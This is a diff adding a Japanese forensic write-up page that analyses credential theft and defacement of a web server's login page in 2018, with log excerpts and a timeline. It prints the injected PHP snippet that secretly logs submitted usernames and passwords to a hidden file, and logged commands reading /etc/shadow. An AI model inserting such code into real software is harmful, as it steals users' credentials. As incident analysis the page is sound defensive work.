@@ -1,0 +1,71 @@
+---
+title: 情報窃取と改ざん
+description: 認証情報の収集とWebコンテンツ改ざん
+---
+
+import Evidence from '../../../components/Evidence.astro';
+import Verdict from '../../../components/Verdict.astro';
+
+# 情報窃取とWeb改ざん
+
+<Verdict>
+  <p>
+    ログイン画面は正常に動いているように見えたが、入力されたIDとパスワードを別のファイルへ保存していた。
+    攻撃者はそのファイルをHTTPで取得し、最後にトップページを差し替えた。
+  </p>
+</Verdict>
+
+## 認証情報の窃取
+
+稼働中の`login.php`には、配布されたバックアップには存在しない次の処理が追加されていた。
+
+```php title="改ざんされたlogin.php" {1}
+file_put_contents(
+    "tmp/.z",
+    "$_POST[loginid]/$_POST[password]\n",
+    FILE_APPEND
+);
+```
+
+この処理は認証結果を確認していない。
+正しいかどうかに関係なく、フォームへ入力されたIDとパスワードを`tmp/.z`へ追記する。
+
+<Evidence title="認証情報を保存したファイル" source="/var/www/html/webmix3/tmp/.z">
+  <p>20行の入力値が記録されていた。</p>
+  <p>重複を除くと10組で、そのうち8組はDBのパスワードハッシュと一致した。</p>
+  <p>HTTPログとMySQLログでは、`192.168.11.204`によるアカウント作成と、そのアカウントへのログインが同じ秒に対応している。</p>
+  <p>この1組を除き、被害を受けた利用者は7組と評価する。</p>
+  <p>IDとパスワードの実値は掲載しない。</p>
+</Evidence>
+
+<Evidence title="改ざんと取得の時系列" source="secureログ / Apacheアクセスログ">
+  <p>sudoで`login.php`を編集した記録と、認証情報の保存先`tmp/.z`をHTTPで取得した記録が残っていた。</p>
+
+```text
+Sep 26 11:00:50 sns sudo: apache : TTY=pts/2 ; PWD=/var/www ; USER=root ; COMMAND=/bin/vi /var/www/html/webmix3/login.php
+Sep 26 11:02:49 sns sudo: apache : TTY=pts/2 ; PWD=/var/www/html/webmix3 ; USER=root ; COMMAND=/bin/vi /var/www/html/webmix3/login.php
+192.168.11.204 - - [28/Sep/2018:15:17:24 +0900] "GET /tmp/.z HTTP/1.1" 200 235
+192.168.11.204 - - [28/Sep/2018:19:00:57 +0900] "GET /tmp/.z HTTP/1.1" 200 283
+```
+
+</Evidence>
+
+## システムファイルの取得
+
+Webシェルでは`cat /etc/passwd`が実行されていた。
+さらに2018年9月28日17時45分、secureログにはapacheユーザーがsudoで`cat /etc/shadow`を実行した記録がある。
+
+## トップページの改ざん
+
+`/var/www/html/webmix3/index.html`の更新日時は2018年9月28日18時09分だった。
+同じ時刻に`192.168.11.143`からWebシェルへのPOSTが記録されていた。
+内容には`Hacked by Mr.AYUSAM`と記載されていた。
+
+```text title="secureログから確認した操作"
+Sep 28 18:11:55 sns sudo: apache : TTY=pts/2 ; PWD=/var/www/html/webmix3/tmp ; USER=root ; COMMAND=/bin/mv index.html /var/www/html/webmix3
+Sep 28 18:15:15 sns sudo: apache : TTY=pts/2 ; PWD=/var/www/html/webmix3 ; USER=root ; COMMAND=/bin/rm index.php
+```
+
+`index.html`の配置と`index.php`の削除は、`192.168.11.204`からapacheへSSHログインした後のsudo操作として記録されている。
+`index.html`を移動した2分後の2018年9月28日18時13分には、Webシェルを設置した`192.168.11.143`から`/index.html`へのアクセスがあった。
+`.143`が改ざん用ファイルを用意し、`.204`が公開ディレクトリへの配置と元ページの削除を行った流れと一致する。
